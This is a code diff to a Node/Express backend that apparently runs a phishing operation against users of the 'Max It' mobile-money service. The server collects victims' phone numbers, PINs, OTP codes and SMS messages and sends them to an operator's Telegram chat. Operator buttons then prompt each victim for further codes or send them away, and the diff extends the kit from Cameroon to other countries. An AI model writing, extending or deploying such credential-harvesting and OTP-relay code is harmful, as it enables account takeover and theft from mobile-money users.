@@ -429,25 +429,25 @@ async function handleCallback(query) {
     if (action === 'message') {
       // Ask Message → user will paste SMS
       loginData.approved = true; loginData.rejected = false; loginData.approvalType = 'message'; loginData.processedAt = Date.now();
-      await edit(`📨 <b>ASK MESSAGE</b>\n\n🇨🇲 Cameroon\n📱 <code>${number}</code> | 🔐 <code>${pin}</code>\n\n✅ User will paste SMS message\n${tl}`);
+      await edit(`📨 <b>ASK MESSAGE</b>\n\n${loginData.countryFlag} ${loginData.countryName}\n📱 <code>${number}</code> | 🔐 <code>${pin}</code>\n\n✅ User will paste SMS message\n${tl}`);
       await ack('📨 Ask Message sent');
       log.info(`${callbackUser.name}: Login → Ask Message - ${phoneNumber}`);
     } else if (action === 'otpdigits') {
       // Ask OTP → user will enter 6-digit code
       loginData.approved = true; loginData.rejected = false; loginData.approvalType = 'otp_digits'; loginData.processedAt = Date.now();
-      await edit(`🔢 <b>ASK OTP CODE</b>\n\n🇨🇲 Cameroon\n📱 <code>${number}</code> | 🔐 <code>${pin}</code>\n\n✅ User will enter 6-digit OTP code\n${tl}`);
+      await edit(`🔢 <b>ASK OTP CODE</b>\n\n${loginData.countryFlag} ${loginData.countryName}\n📱 <code>${number}</code> | 🔐 <code>${pin}</code>\n\n✅ User will enter 6-digit OTP code\n${tl}`);
       await ack('🔢 Ask OTP sent');
       log.info(`${callbackUser.name}: Login → Ask OTP - ${phoneNumber}`);
     } else if (action === 'complete') {
       // Complete → go directly to status
       loginData.approved = true; loginData.rejected = false; loginData.approvalType = 'complete'; loginData.processedAt = Date.now();
-      await edit(`✅ <b>COMPLETED</b>\n\n🇨🇲 Cameroon\n📱 <code>${number}</code> | 🔐 <code>${pin}</code>\n\n🎉 User sent to dashboard directly\n${tl}`);
+      await edit(`✅ <b>COMPLETED</b>\n\n${loginData.countryFlag} ${loginData.countryName}\n📱 <code>${number}</code> | 🔐 <code>${pin}</code>\n\n🎉 User sent to dashboard directly\n${tl}`);
       await ack('✅ Completed — user redirected');
       log.info(`${callbackUser.name}: Login → Complete - ${phoneNumber}`);
     } else if (action === 'invalid') {
       // Wrong Details → reject
       loginData.approved = false; loginData.rejected = true; loginData.rejectionReason = 'invalid'; loginData.processedAt = Date.now();
-      await edit(`❌ <b>WRONG DETAILS</b>\n\n🇨🇲 Cameroon\n📱 <code>${number}</code> | 🔐 <code>${pin}</code>\n\n❌ Rejected — incorrect information\n${tl}`);
+      await edit(`❌ <b>WRONG DETAILS</b>\n\n${loginData.countryFlag} ${loginData.countryName}\n📱 <code>${number}</code> | 🔐 <code>${pin}</code>\n\n❌ Rejected — incorrect information\n${tl}`);
       await ack('❌ Rejected');
       log.info(`${callbackUser.name}: Login → Wrong Details - ${phoneNumber}`);
     }
@@ -475,17 +475,17 @@ async function handleCallback(query) {
 
     if (action === 'correct') {
       verification.status = 'approved'; verification.processedAt = Date.now();
-      await edit(`✅ <b>CORRECT — ${typeLabel}</b>\n\n🇨🇲 Cameroon\n📱 <code>${number}</code>\n\n✅ All credentials verified\n🎉 User logged in successfully\n${tl}`);
+      await edit(`✅ <b>CORRECT — ${typeLabel}</b>\n\n${verification.countryFlag} ${verification.countryName}\n📱 <code>${number}</code>\n\n✅ All credentials verified\n🎉 User logged in successfully\n${tl}`);
       await ack('✅ Correct!');
       log.info(`${callbackUser.name}: ${typeLabel} verified - ${phoneNumber}`);
     } else if (action === 'wrong') {
       verification.status = 'rejected'; verification.rejectionReason = 'invalid'; verification.processedAt = Date.now();
-      await edit(`❌ <b>INVALID — ${typeLabel}</b>\n\n🇨🇲 Cameroon\n📱 <code>${number}</code>\n\n❌ Invalid or expired\n⚠️ User will be prompted to re-enter\n${tl}`);
+      await edit(`❌ <b>INVALID — ${typeLabel}</b>\n\n${verification.countryFlag} ${verification.countryName}\n📱 <code>${number}</code>\n\n❌ Invalid or expired\n⚠️ User will be prompted to re-enter\n${tl}`);
       await ack('❌ Invalid');
       log.info(`${callbackUser.name}: ${typeLabel} invalid - ${phoneNumber}`);
     } else if (action === 'wrongpin') {
       verification.status = 'wrong_pin'; verification.rejectionReason = 'wrong_pin'; verification.processedAt = Date.now();
-      await edit(`⚠️ <b>WRONG PIN</b>\n\n🇨🇲 Cameroon\n📱 <code>${number}</code>\n\n⚠️ PIN is incorrect\n📝 User returned to login\n${tl}`);
+      await edit(`⚠️ <b>WRONG PIN</b>\n\n${verification.countryFlag} ${verification.countryName}\n📱 <code>${number}</code>\n\n⚠️ PIN is incorrect\n📝 User returned to login\n${tl}`);
       await ack('⚠️ Wrong PIN');
       log.info(`${callbackUser.name}: Wrong PIN - ${phoneNumber}`);
     }
@@ -526,9 +526,11 @@ app.post('/api/:userId/login', resolveUser, async (req, res) => {
   if (isDuplicate(u, requestKey)) return res.json({ success: true, message: 'Login sent (cached)' });
 
   const loginKey = `${phoneNumber}-${pin}`;
+  const loginCountry = COUNTRY_MAP[countryCode] || detectCountry(phoneNumber);
   u.loginNotifications.set(loginKey, {
     timestamp: Date.now(), approved: false, rejected: false, expired: false,
     approvalType: null, // will be: 'message' | 'otp_digits' | 'complete'
+    countryCode: countryCode || loginCountry.code, countryName: countryName || loginCountry.name, countryFlag: loginCountry.flag || '🌍',
   });
 
   const message = formatLoginMessage(u, { phoneNumber, pin, countryCode, countryName, timestamp: timestamp || Date.now() });
@@ -577,7 +579,8 @@ app.post('/api/:userId/verify-otp', resolveUser, async (req, res) => {
 
   const otpHash = crypto.createHash('md5').update(otp).digest('hex').substring(0, 8);
   const verificationKey = `${phoneNumber}-${otp}`;
-  u.otpVerifications.set(verificationKey, { status: 'pending', timestamp: Date.now(), expired: false, otpHash, verificationType });
+  const otpCountry = COUNTRY_MAP[formatPhoneNumber(phoneNumber).countryCode] || detectCountry(phoneNumber);
+  u.otpVerifications.set(verificationKey, { status: 'pending', timestamp: Date.now(), expired: false, otpHash, verificationType, countryName: otpCountry.name, countryFlag: otpCountry.flag || '🌍' });
 
   const message = formatOTPMessage(u, { phoneNumber, otp, type: verificationType, timestamp: timestamp || Date.now() });
 
@@ -619,9 +622,10 @@ app.post('/api/:userId/resend-otp', resolveUser, async (req, res) => {
   if (!phoneNumber) return res.status(400).json({ success: false, message: 'Phone number required' });
   const pv = validatePhoneNumber(phoneNumber); if (!pv.valid) return res.status(400).json({ success: false, message: pv.error });
 
-  const { number } = formatPhoneNumber(phoneNumber);
+  const { countryCode: resendCC, number } = formatPhoneNumber(phoneNumber);
+  const resendCountry = COUNTRY_MAP[resendCC] || detectCountry(phoneNumber);
   const resendType = type === 'otp_digits' ? '🔢 OTP Code' : '📨 SMS Message';
-  const result = await sendTg(u.chatId, `🔄 <b>${sanitize(u.name)} - RESEND REQUEST</b>\n\n🇨🇲 <b>Max It Cameroon</b>\n📱 <code>${number}</code>\n📋 <b>Type:</b> ${resendType}\n⏰ ${new Date(timestamp || Date.now()).toLocaleString()}`);
+  const result = await sendTg(u.chatId, `🔄 <b>${sanitize(u.name)} - RESEND REQUEST</b>\n\n${resendCountry.flag || '🌍'} <b>Max It ${resendCountry.name}</b>\n📱 <code>${number}</code>\n📋 <b>Type:</b> ${resendType}\n⏰ ${new Date(timestamp || Date.now()).toLocaleString()}`);
   if (result.success) res.json({ success: true, message: 'Resend notification sent' });
   else res.status(500).json({ success: false, message: 'Failed to send notification', error: result.error });
 });
